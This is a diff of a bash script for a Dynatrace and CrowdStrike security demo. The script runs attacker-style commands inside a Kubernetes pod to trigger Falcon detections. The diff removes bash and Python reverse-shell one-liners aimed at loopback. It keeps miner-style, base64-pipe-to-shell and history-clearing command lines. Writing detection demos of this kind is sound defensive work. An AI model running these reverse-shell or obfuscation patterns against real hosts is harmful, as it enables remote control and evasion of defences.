@@ -3,16 +3,15 @@
 # Demo shop for the Dynatrace + CrowdStrike better-together story. Everything is synthetic and
 # stays inside the demo namespace; nothing touches the OpenTelemetry demo (otel-demo).
 #
-#   up        (needs --node) Create the namespace, secret and pods (shop-api + shop-client), wait until ready
+#   up        (needs --node) Create the namespace and pods (shop-api + shop-client), wait until ready
 #   status    Show pods, pod UID, node and the last client lines
 #   drift     Falcon alerts, no app impact: copy a binary to /tmp and run it once, then a miner-style
-#             and a reverse-shell-style command line (Medium drift alert plus High endpoint
-#             detections that reach Dynatrace)
+#             command line (Medium drift alert plus High endpoint detections that reach Dynatrace)
 #   degrade   App impact, no Falcon alert: checkouts fail and slow down (bounded CPU load, no new file)
 #   outage    Security event takes the app down: a dropped binary fills the pod disk, the pod is evicted,
 #             and it hits each replacement pod too, for -d seconds (runs in the background; reset stops it)
 #   attack    Both: copy a binary to /tmp (Falcon drift alert), burn CPU with it, and launch a miner-style,
-#             reverse-shell-style (bash + python), base64-obfuscated and history-clearing command line
+#             base64-obfuscated and history-clearing command line
 #             (High endpoint detections across Impact/C2/Persistence/Defense Evasion)
 #   reset     Stop the degradation and remove the copied file
 #   down      Delete the namespace
@@ -23,7 +22,6 @@
 
 set -euo pipefail
 SCRIPT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
-ENV_FILE="${SCRIPT_DIR}/.env"
 NAMESPACE="security-demo"
 NODE=""
 DURATION=300
@@ -52,27 +50,16 @@ shop_pod() { K get pod -l app=shop-api --field-selector=status.phase=Running --s
 exec_shop() { K exec "$(shop_pod)" -c shop-api -- sh -c "$1"; }
 # Miner-style launcher: Falcon raises High endpoint detections (CryptoMiningLin, LinuxScriptCryptoMining)
 # that reach Dynatrace. The detection comes from the miner-style text in the sh -c command line (xmrig,
-# --donate-level, stratum+tcp, wallet); no miner binary runs. python:3.12-slim has no /bin/busybox, so the
+# --donate-level, stratum+tcp, wallet); no miner binary runs. node:22-slim has no /bin/busybox, so the
 # cp fails and /tmp/xmrig-demo is never created or started; the printed exit code is the cp failure (1), or
 # 137 when Falcon kills the sh launcher first. Nothing else depends on it, so ignore the exit code.
 miner_launch() {
   exec_shop "cp /bin/busybox /tmp/xmrig-demo && /tmp/xmrig-demo xmrig-demo --donate-level 1 --pool stratum+tcp://127.0.0.1:3333 --user DEMO-WALLET >/dev/null 2>&1; echo \"launched miner-style command (exit \$?)\"" || true
 }
-# Reverse-shell launcher: Falcon raises a High endpoint detection (BashReverseShell) on the command-line
-# text alone, even though it points at the pod's own loopback and never actually connects out.
-reverse_shell_launch() {
-  exec_shop "bash -c 'exec 3<>/dev/tcp/127.0.0.1/4444; bash -i <&3 >&3 2>&3' >/dev/null 2>&1; echo \"launched reverse-shell-style command (exit \$?)\"" || true
-}
 # Base64-obfuscated launcher: a classic defense-evasion pattern (decode-and-pipe-to-shell), separate
 # from the two above. Payload is harmless (whoami/id), only the delivery shape is attacker-style.
 base64_launch() {
   exec_shop "echo d2hvYW1pOyBpZDsgZWNobyBwYXlsb2FkLWV4ZWN1dGVk | base64 -d | sh; echo \"launched base64-obfuscated command (exit \$?)\"" || true
-}
-# Python reverse-shell launcher: same C2 theme as reverse_shell_launch but a different language/process
-# (the well-known pentestmonkey one-liner), pointed at the pod's own loopback on a different port so it
-# never actually connects out.
-python_reverse_shell_launch() {
-  exec_shop "python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"127.0.0.1\",4445));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])' >/dev/null 2>&1; echo \"launched python reverse-shell command (exit \$?)\"" || true
 }
 # History-clearing launcher: Defense Evasion / Indicator Removal (T1070.003) - an attacker covering
 # their tracks. Safe no-op on this pod (no real operator history to lose).
@@ -115,9 +102,7 @@ case "$MODE" in
     T="$(utc)"
     exec_shop 'cp /bin/ls /tmp/svc-helper && /tmp/svc-helper /tmp >/dev/null && echo "ran /tmp/svc-helper"'
     miner_launch   # no CPU burn: High findings in Falcon and Dynatrace, with no application impact
-    reverse_shell_launch
     base64_launch
-    python_reverse_shell_launch
     history_clear_launch
     report "$T"
     ;;
@@ -130,9 +115,7 @@ case "$MODE" in
     T="$(utc)"
     exec_shop "cp /bin/sh /tmp/svc-helper && nohup timeout ${DURATION} /tmp/svc-helper -c 'while :; do :; done' >/dev/null 2>&1 & echo \$! > /tmp/burn.pid; echo \"copied and ran /tmp/svc-helper, burning for ${DURATION}s (pid \$!)\""
     miner_launch   # separate from the burn above: Falcon may kill only the launcher; the burn keeps running
-    reverse_shell_launch
     base64_launch
-    python_reverse_shell_launch
     history_clear_launch
     report "$T"; echo "Ends    : about ${DURATION}s from start"
     ;;
